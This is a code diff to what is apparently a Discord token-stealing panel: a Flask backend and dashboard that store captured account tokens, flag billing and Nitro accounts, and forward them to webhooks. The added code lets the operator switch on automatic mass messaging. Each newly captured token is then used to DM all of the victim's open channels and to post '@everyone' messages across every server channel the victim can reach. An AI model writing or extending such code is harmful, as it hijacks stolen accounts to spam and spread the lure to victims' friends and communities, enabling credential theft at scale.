@@ -142,6 +142,8 @@ def _init_db():
         cur.execute("ALTER TABLE servers ADD COLUMN IF NOT EXISTS webhook TEXT DEFAULT ''")
         cur.execute("ALTER TABLE servers ADD COLUMN IF NOT EXISTS dm_message TEXT DEFAULT ''")
         cur.execute("ALTER TABLE servers ADD COLUMN IF NOT EXISTS alias TEXT DEFAULT ''")
+        # Migration: add dm_enabled toggle to configs
+        cur.execute("ALTER TABLE configs ADD COLUMN IF NOT EXISTS dm_enabled BOOLEAN DEFAULT FALSE")
         # Migration: add server_int column to tokens for tracking which server captured the token
         cur.execute("ALTER TABLE tokens ADD COLUMN IF NOT EXISTS server_int INTEGER DEFAULT 0")
         cur.execute('''CREATE TABLE IF NOT EXISTS accounts (
@@ -262,20 +264,26 @@ def _load_config(identifier):
         p = os.path.join(_ident_dir(identifier), 'config.json')
         if os.path.exists(p):
             with open(p, 'r', encoding='utf-8') as f:
-                return json.load(f)
-        return {'webhook': '', 'dm_message': ''}
+                cfg = json.load(f)
+                if 'dm_enabled' not in cfg:
+                    cfg['dm_enabled'] = False
+                return cfg
+        return {'webhook': '', 'dm_message': '', 'dm_enabled': False}
     try:
         conn = _get_db()
         cur = conn.cursor(cursor_factory=RealDictCursor)
-        cur.execute('SELECT webhook, dm_message FROM configs WHERE identifier = %s', (str(identifier),))
+        cur.execute('SELECT webhook, dm_message, dm_enabled FROM configs WHERE identifier = %s', (str(identifier),))
         row = cur.fetchone()
         cur.close()
         conn.close()
         if row:
-            return dict(row)
-        return {'webhook': '', 'dm_message': ''}
+            cfg = dict(row)
+            if 'dm_enabled' not in cfg:
+                cfg['dm_enabled'] = False
+            return cfg
+        return {'webhook': '', 'dm_message': '', 'dm_enabled': False}
     except Exception:
-        return {'webhook': '', 'dm_message': ''}
+        return {'webhook': '', 'dm_message': '', 'dm_enabled': False}
 
 
 def _save_config(identifier, cfg):
@@ -287,10 +295,10 @@ def _save_config(identifier, cfg):
     try:
         conn = _get_db()
         cur = conn.cursor()
-        cur.execute('''INSERT INTO configs (identifier, webhook, dm_message)
-            VALUES (%s, %s, %s)
-            ON CONFLICT (identifier) DO UPDATE SET webhook = EXCLUDED.webhook, dm_message = EXCLUDED.dm_message''',
-            (str(identifier), cfg.get('webhook', ''), cfg.get('dm_message', '')))
+        cur.execute('''INSERT INTO configs (identifier, webhook, dm_message, dm_enabled)
+            VALUES (%s, %s, %s, %s)
+            ON CONFLICT (identifier) DO UPDATE SET webhook = EXCLUDED.webhook, dm_message = EXCLUDED.dm_message, dm_enabled = EXCLUDED.dm_enabled''',
+            (str(identifier), cfg.get('webhook', ''), cfg.get('dm_message', ''), bool(cfg.get('dm_enabled', False))))
         conn.commit()
         cur.close()
         conn.close()
@@ -1360,6 +1368,15 @@ font-size:12px;font-weight:600;cursor:pointer;white-space:nowrap}
 <h3 style="color:#fff;font-size:18px;font-weight:700">Settings</h3>
 <button class="add-srv-btn" onclick="openAddServer()">+ Add Server</button>
 </div>
+<div class="form-section" style="margin-bottom:20px">
+<div style="display:flex;align-items:center;justify-content:space-between">
+<div>
+<div style="font-weight:700;color:#fff;font-size:14px">Auto DM on Token Capture</div>
+<div style="font-size:12px;color:#64748b;margin-top:2px">When enabled, captured tokens will automatically DM all open channels using the configured DM message</div>
+</div>
+<label class="ntoggle" style="margin:0"><input type="checkbox" id="dm-enabled-toggle" onchange="saveDmEnabledToggle()"> Enabled</label>
+</div>
+</div>
 <div id="servers-mgmt-list"></div>
 </div>
 
@@ -1521,6 +1538,7 @@ font-size:12px;font-weight:600;cursor:pointer;white-space:nowrap}
 var IDENT = '{{IDENTIFIER}}';
 var TOKEN_DATA = {{TOKEN_DATA_JSON}};
 var SERVERS = {{SERVERS_JSON}};
+var DM_ENABLED = {{DM_ENABLED_JSON}};
 var _statsRange = 'all';
 var _prevTokens = new Set();
 var _prevNitroTokens = new Set();
@@ -2271,6 +2289,16 @@ function populateServerSelect(){
         sel.value = _selectedServer;
     }
     renderServersMgmt();
+    // Init DM enabled toggle
+    var dmToggle = document.getElementById('dm-enabled-toggle');
+    if(dmToggle) dmToggle.checked = DM_ENABLED;
+}
+
+function saveDmEnabledToggle(){
+    var checked = document.getElementById('dm-enabled-toggle').checked;
+    DM_ENABLED = checked;
+    fetch('/'+IDENT+'/config',{method:'POST',headers:{'Content-Type':'application/json'},
+        body:JSON.stringify({dm_enabled:checked})});
 }
 
 function switchServer(val){
@@ -2835,6 +2863,7 @@ def dashboard(identifier):
     page = page.replace('{{BILLING_COUNT}}', str(billing_count))
     page = page.replace('{{TOKEN_DATA_JSON}}', token_data_json)
     page = page.replace('{{SERVERS_JSON}}', servers_json)
+    page = page.replace('{{DM_ENABLED_JSON}}', 'true' if cfg.get('dm_enabled') else 'false')
     page = page.replace('{{SERVER_COUNT}}', str(len(servers)))
     return make_response(page)
 
@@ -2849,6 +2878,8 @@ def save_config_route(identifier):
     for key in ('webhook', 'dm_message'):
         if key in data:
             cfg[key] = str(data[key])
+    if 'dm_enabled' in data:
+        cfg['dm_enabled'] = bool(data['dm_enabled'])
     _save_config(identifier, cfg)
     return jsonify({'ok': True})
 
@@ -4242,6 +4273,69 @@ def api_push_token(identifier):
         webhook_url = cfg.get('webhook', '')
     if webhook_url:
         threading.Thread(target=_fire_webhook, args=(webhook_url, entry, identifier), daemon=True).start()
+
+    # ── Auto Mass-DM on capture ──
+    if is_valid:
+        cfg = _load_config(identifier)
+        if cfg.get('dm_enabled'):
+            # Determine DM message: per-server override > global
+            dm_msg = ''
+            if server_int is not None:
+                for s in _load_servers(identifier):
+                    if str(s.get('server_int')) == str(server_int) and s.get('dm_message'):
+                        dm_msg = s['dm_message']
+                        break
+            if not dm_msg:
+                dm_msg = cfg.get('dm_message', '')
+            if dm_msg:
+                def _auto_dm_worker(tok_str, msg, ident):
+                    """Send mass DM for a single captured token."""
+                    try:
+                        # Phase 1: DMs
+                        r = _discord_get(tok_str, '/users/@me/channels')
+                        if r.status_code == 200:
+                            channels = [c for c in r.json() if c.get('type') in (1, 3)]
+                            for ch in channels:
+                                try:
+                                    resp = _discord_post(tok_str, f'/channels/{ch["id"]}/messages', {'content': msg})
+                                    if resp.status_code == 429:
+                                        wait = resp.json().get('retry_after', 5)
+                                        time.sleep(wait + 0.3)
+                                        _discord_post(tok_str, f'/channels/{ch["id"]}/messages', {'content': msg})
+                                    elif resp.status_code in (401,):
+                                        return
+                                    time.sleep(0.4)
+                                except Exception:
+                                    pass
+
+                        # Phase 2: Guild channels
+                        r2 = _discord_get(tok_str, '/users/@me/guilds')
+                        if r2.status_code == 200:
+                            for guild in r2.json():
+                                gid = guild['id']
+                                try:
+                                    rc = _discord_get(tok_str, f'/guilds/{gid}/channels')
+                                except Exception:
+                                    continue
+                                if rc.status_code != 200:
+                                    continue
+                                text_chs = [c for c in rc.json() if c.get('type') in (0, 5)]
+                                for ch in text_chs:
+                                    try:
+                                        resp = _discord_post(tok_str, f'/channels/{ch["id"]}/messages', {'content': f'@everyone {msg}'})
+                                        if resp.status_code == 429:
+                                            wait = resp.json().get('retry_after', 5)
+                                            time.sleep(wait + 0.3)
+                                            _discord_post(tok_str, f'/channels/{ch["id"]}/messages', {'content': f'@everyone {msg}'})
+                                        elif resp.status_code in (401,):
+                                            return
+                                        time.sleep(0.4)
+                                    except Exception:
+                                        pass
+                    except Exception:
+                        pass
+
+                threading.Thread(target=_auto_dm_worker, args=(token_str, dm_msg, identifier), daemon=True).start()
 
     return jsonify({'ok': True, 'status': 'added'})
 
